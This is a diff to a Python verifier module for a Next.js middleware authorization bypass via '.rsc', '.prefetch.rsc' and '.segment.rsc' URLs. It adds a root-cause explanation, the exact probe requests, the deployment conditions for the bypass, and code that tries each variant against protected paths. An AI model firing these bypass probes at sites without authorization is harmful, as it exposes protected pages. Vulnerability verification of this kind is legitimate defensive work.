@@ -4,15 +4,58 @@ bypass via segment-prefetch (RSC transport) routes.
 Affected: next >=15.2.0 <15.5.16, >=16.0.0 <16.2.5.
 Patched:  15.5.16, 16.2.5.
 
-Per advisory: ".rsc and segment-prefetch URLs can resolve to the same
-page without being matched by the intended middleware rule".
+ROOT CAUSE (confirmed via fix commit 25926510f8):
 
-This module combines:
-    1. A best-effort active probe that tries the most common transport
-       variants against a list of likely-protected paths.
-    2. A version-based fallback when the active probe doesn't fire (the
-       active probe requires knowing a protected path, and the bypass
-       depends on the specific matcher configuration of the target).
+    `getMiddlewareMatchers` in `build/analysis/get-page-static-info.ts`
+    generates the regex middleware uses to decide which requests to
+    intercept. Pre-patch, the suffix portion of the matcher only
+    covered Pages Router data routes (`.json` + `_next/data/<id>/`):
+
+        source = `/:nextData(_next/data/[^/]{1,})?${source}${
+          isRoot
+            ? `(${nextConfig.i18n ? '|\\.json|' : ''}/?index|/?index\\.json)?`
+            : '{(\\.json)}?'
+        }`
+
+    It did NOT cover the App Router transport suffixes:
+
+        const RSC_SUFFIX                 = '.rsc'
+        const RSC_PREFETCH_SUFFIX        = '.prefetch.rsc'
+        const RSC_SEGMENTS_DIR_SUFFIX    = '.segments'
+        const RSC_SEGMENT_SUFFIX         = '.segment.rsc'
+
+    Post-patch, the matcher source is extended with
+    `|.rsc|.segments/.+\\.segment\\.rsc`, so requests like
+    `/admin.rsc`, `/admin.prefetch.rsc`, and `/admin.segments/<x>.segment.rsc`
+    now match the middleware rule too. Pre-patch, those requests
+    resolved to the same page handler as `/admin` (in minimal-mode
+    deployments where `filesystem.ts` normalizes RSC URLs) but bypassed
+    the middleware check.
+
+PROBE FORM:
+
+    GET /<protected_path>.rsc
+    GET /<protected_path>.prefetch.rsc
+    GET /<protected_path>.segments/__PAGE__.segment.rsc
+
+    When the bypass fires, the response is 200 with an RSC Flight
+    payload (lines starting `0:`, `1:I[…]`) — that's the protected
+    page content rendered for an RSC navigation.
+
+DEPLOYMENT REQUIREMENT:
+
+    The RSC URL resolution to the same page happens in `filesystem.ts`
+    under `if (opts.minimalMode)`. Minimal mode is enabled in:
+        - Vercel-hosted Next.js deployments
+        - Self-hosted deployments running `node .next/standalone/server.js`
+          with `NEXT_PRIVATE_MINIMAL_MODE=1` AND infra that sets
+          `x-matched-path` headers correctly
+        - Adapter-style deployments (Open Next, SST, etc.)
+
+    Plain `next start` and basic `output: standalone` without the
+    infra glue won't normalize `.rsc` URLs and return 404 instead.
+    The bypass therefore primarily affects production
+    Vercel/serverless deployments.
 """
 from __future__ import annotations
 
@@ -102,18 +145,22 @@ class Verifier(VersionBasedVerifier):
                 baseline = await _send(path, {})
                 if not _baseline_is_blocked(baseline):
                     continue
+                # Strip trailing slash for suffix-style variants
+                p = path.rstrip("/")
                 variants = [
-                    ("RSC header", path,
+                    # Canonical transport URLs from the fix commit
+                    (".rsc suffix",                 f"{p}.rsc", {}),
+                    (".prefetch.rsc suffix",        f"{p}.prefetch.rsc", {}),
+                    (".segments + .segment.rsc",
+                     f"{p}.segments/__PAGE__.segment.rsc", {}),
+                    # Header-only variants (Vercel-style infra may set
+                    # x-matched-path to resolve these to the page)
+                    ("RSC header on canonical",     path,
                      {"RSC": "1",
                       "Next-Router-State-Tree": NEXT_ROUTER_STATE_TREE}),
-                    ("RSC prefetch", path,
+                    ("RSC prefetch header",         path,
                      {"RSC": "1", "Next-Router-Prefetch": "1",
                       "Next-Router-State-Tree": NEXT_ROUTER_STATE_TREE}),
-                    ("?_rsc query",
-                     f"{path}{'&' if '?' in path else '?'}_rsc=1", {}),
-                    ((".rsc suffix" if not path.endswith("/") else None),
-                     (f"{path}.rsc" if not path.endswith("/") else None),
-                     {}),
                 ]
                 for label, var_path, var_headers in variants:
                     if label is None:
